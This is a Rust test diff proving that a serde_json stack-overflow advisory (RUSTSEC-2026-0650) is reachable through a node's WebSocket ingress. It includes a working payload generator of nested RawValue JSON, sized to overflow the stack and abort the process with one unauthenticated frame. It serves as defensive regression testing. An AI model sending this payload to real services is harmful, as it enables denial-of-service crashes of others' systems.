@@ -1708,4 +1708,81 @@ mod tests {
 
     const CLAIM_ITEM_FLAG_RECLAIMED_FOR_TESTS: u8 =
         crate::ingress::claim::CLAIM_ITEM_FLAG_RECLAIMED;
+
+    /// RUSTSEC-2026-0650 advisory payload: a deeply nested structure smuggled
+    /// through the `"$serde_json::private::RawValue"` key so each re-parse resets
+    /// serde_json's recursion limit while native stack usage keeps growing.
+    fn reach_0650_payload(layers: usize) -> String {
+        let mut nested = "1".to_string();
+        for _ in 0..layers {
+            let text = format!("{}{nested}{}", "[".repeat(120), "]".repeat(120))
+                .replace('\\', "\\u005c")
+                .replace('"', "\\u0022");
+            nested = format!(r#"{{"$serde_json::private::RawValue":"{text}"}}"#);
+        }
+        nested
+    }
+
+    /// Proves RUSTSEC-2026-0650 is reachable through the real ingress router:
+    /// one unauthenticated WebSocket text frame on `/api/v1/ws` is parsed at
+    /// line 592 by `serde_json::from_str::<serde_json::Value>`. With serde_json
+    /// 1.0.154 (the `raw_value` feature is on across the workspace via alloy and
+    /// axum) the nested-RawValue frame overflows the ingress worker's 2 MiB stack
+    /// and aborts the whole node process.
+    ///
+    /// The crash is a SIGABRT that kills the process, so the work runs in a
+    /// re-exec'd child; the parent asserts the child died from the abort. On a
+    /// patched serde_json (>= 1.0.157) the child exits cleanly.
+    ///
+    /// Run: `cargo test -p nox-node --lib reach_0650_ws_frame_crashes_ingress -- --nocapture`
+    #[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+    async fn reach_0650_ws_frame_crashes_ingress() {
+        use futures::SinkExt;
+        use std::os::unix::process::ExitStatusExt;
+        use tokio_tungstenite::tungstenite::Message as WsMessage;
+
+        const CHILD_ENV: &str = "NOX_REACH_0650_CHILD";
+
+        if std::env::var(CHILD_ENV).is_err() {
+            let exe = std::env::current_exe().expect("current_exe");
+            let status = std::process::Command::new(exe)
+                .args([
+                    "reach_0650_ws_frame_crashes_ingress",
+                    "--nocapture",
+                    "--test-threads=1",
+                ])
+                .env(CHILD_ENV, "1")
+                .status()
+                .expect("spawn child");
+            eprintln!("reach_0650 child status: {status:?} signal={:?}", status.signal());
+            assert_eq!(
+                status.signal(),
+                Some(6),
+                "expected child to abort with SIGABRT (stack overflow) on serde_json 1.0.154; \
+                 got {status:?}. A patched serde_json (>= 1.0.157) exits cleanly."
+            );
+            return;
+        }
+
+        // Child: stand up the real ingress router and send the malicious frame.
+        let state = test_state(false);
+        let app = IngressServer::router(state);
+        let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let addr = listener.local_addr().unwrap();
+        tokio::spawn(async move { axum::serve(listener, app).await });
+
+        let (mut ws, _) = tokio_tungstenite::connect_async(format!("ws://{addr}/api/v1/ws"))
+            .await
+            .expect("ws connect");
+        // 50 layers ~ 26 KB: well over the ~11-layer crash threshold and far
+        // under any WebSocket frame limit.
+        let frame = reach_0650_payload(50);
+        eprintln!("reach_0650 child sending {} byte frame", frame.len());
+        ws.send(WsMessage::Text(frame)).await.expect("send frame");
+
+        // Wait for the ingress worker to parse and overflow. Reaching the end
+        // means the parse did not crash (patched serde_json).
+        tokio::time::sleep(Duration::from_secs(10)).await;
+        eprintln!("reach_0650 child survived: frame did not crash the ingress");
+    }
 }
